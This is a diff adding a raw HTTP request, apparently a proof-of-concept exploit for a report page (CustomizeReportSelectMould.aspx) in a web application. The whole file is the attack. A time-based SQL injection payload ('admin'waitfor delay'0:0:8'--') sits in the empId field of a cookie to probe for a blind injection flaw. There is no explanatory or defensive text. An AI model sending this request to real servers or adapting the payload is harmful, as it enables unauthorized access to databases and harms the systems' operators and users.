@@ -1,0 +1,6 @@
+GET /m/Dingding/CustomizeReport/CustomizeReportSelectMould.aspx HTTP/1.1
+Host: 
+User-Agent: Mozilla/5.0 (Kubuntu; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/128.0.0.0 Safari/537.36
+Connection: close
+Cookie: UserCookie={"empId":"admin'waitfor delay'0:0:8'--","corpId": "1"}; ASP.NET_SessionId=rItiO7BoHIs1wTLbe0KCddvt
+Accept-Encoding: gzip
